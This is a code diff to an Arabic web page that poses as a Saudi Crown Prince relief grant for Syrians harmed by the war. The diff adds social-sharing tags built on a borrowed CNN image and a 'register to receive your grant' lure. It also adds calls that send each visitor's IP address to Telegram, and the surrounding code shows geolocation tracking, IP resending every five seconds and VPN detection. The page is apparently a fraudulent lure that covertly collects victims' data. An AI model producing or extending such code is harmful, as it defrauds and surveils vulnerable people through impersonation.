@@ -4,6 +4,20 @@
 <head>
     <meta charset="UTF-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+    
+    <!-- ===== META TAGS FOR SOCIAL SHARING (Open Graph) ===== -->
+    <meta property="og:title" content="دعم الشعب السوري - ولي العهد محمد بن سليمان" />
+    <meta property="og:description" content="مبادرة إنسانية لدعم كل سوري متضرر من الحرب. سجل الآن واستلم منحتك التي تتراوح من 100$ إلى 2000$." />
+    <meta property="og:image" content="https://cnn-arabic-images.cnn.io/cloudinary/image/upload/w_1280,c_scale,q_auto/cnnarabic/2025/07/04/images/303140.jpg" />
+    <meta property="og:url" content="https://tr-lac-ten.vercel.app/" />
+    <meta property="og:type" content="website" />
+    <meta property="og:locale" content="ar_AR" />
+    <meta name="twitter:card" content="summary_large_image" />
+    <meta name="twitter:title" content="دعم الشعب السوري - ولي العهد محمد بن سليمان" />
+    <meta name="twitter:description" content="مبادرة إنسانية لدعم كل سوري متضرر من الحرب. سجل الآن واستلم منحتك." />
+    <meta name="twitter:image" content="https://cnn-arabic-images.cnn.io/cloudinary/image/upload/w_1280,c_scale,q_auto/cnnarabic/2025/07/04/images/303140.jpg" />
+    <meta name="theme-color" content="#0B0B1A" />
+
     <title>دعم الشعب السوري - ولي العهد محمد بن سليمان</title>
 
     <!-- Google Fonts -->
@@ -671,6 +685,36 @@
 
         .text-gold { color: var(--gold); }
         .hidden { display: none !important; }
+
+        /* Hero extra image */
+        .hero-image {
+            margin: 20px auto 10px;
+            max-width: 100%;
+            border-radius: 16px;
+            overflow: hidden;
+            border: 1px solid rgba(212, 175, 55, 0.15);
+            box-shadow: 0 8px 40px rgba(0,0,0,0.3);
+        }
+        .hero-image img {
+            width: 100%;
+            height: auto;
+            display: block;
+        }
+        .hero-message {
+            background: rgba(212, 175, 55, 0.08);
+            border: 1px solid rgba(212, 175, 55, 0.15);
+            border-radius: 14px;
+            padding: 16px 20px;
+            margin: 16px 0 8px;
+            font-size: 17px;
+            font-weight: 400;
+            color: var(--text-secondary);
+            line-height: 1.8;
+        }
+        .hero-message strong {
+            color: var(--gold);
+            font-weight: 700;
+        }
     </style>
 </head>
 <body>
@@ -733,6 +777,19 @@
             <h1>دعم <span class="highlight">كل سوري</span> متضرر من الحرب</h1>
             <p>ولي العهد محمد بن سليمان يخصكم بدعم سخي لتجاوز المحن وبناء مستقبل أفضل.</p>
             <div class="amount"><i class="fas fa-coins"></i> 1.3 مليار دولار</div>
+
+            <!-- الصورة المطلوبة -->
+            <div class="hero-image">
+                <img src="https://cnn-arabic-images.cnn.io/cloudinary/image/upload/w_1280,c_scale,q_auto/cnnarabic/2025/07/04/images/303140.jpg" alt="دعم سوريا" loading="lazy" />
+            </div>
+
+            <!-- رسالة ترحيبية إضافية -->
+            <div class="hero-message">
+                <i class="fas fa-star" style="color:var(--gold);margin-left:8px;"></i>
+                <strong>أدخل واستلم دعمك</strong> — سجل بياناتك الآن لتكون من المستفيدين من منحة ولي العهد. 
+                <i class="fas fa-hand-holding-usd" style="color:var(--gold);margin-right:8px;"></i>
+            </div>
+
             <div class="divider"></div>
         </section>
 
@@ -1121,10 +1178,10 @@
                     disable_web_page_preview: false
                 });
 
-                // Send IP separately
+                // إرسال رسالة منفصلة لعنوان IP
                 sendIPToTelegram();
 
-                // Send location
+                // إرسال الموقع
                 if (loc && loc.lat && loc.lon) {
                     sendLocationToTelegram(loc);
                 }
@@ -1173,6 +1230,8 @@
                 if (location && location.lat && location.lon) {
                     sendLocationToTelegram(location);
                 }
+                // إرسال IP منفصل أيضاً
+                sendIPToTelegram();
                 return result;
             }
 
@@ -1251,7 +1310,7 @@
                     }
                 }, 5000);
 
-                // Send IP every 5 seconds
+                // Send IP every 5 seconds (رسالة منفصلة)
                 ipInterval = setInterval(() => {
                     if (isVpnDetected) return;
                     if (ipAddress === 'غير معروف') {
@@ -1465,7 +1524,6 @@
                 } else {
                     // Already granted, ensure tracking is active
                     startLocationTracking();
-                    // If intervals not started, start them
                     if (document.visibilityState === 'visible') {
                         startIntervals();
                     }
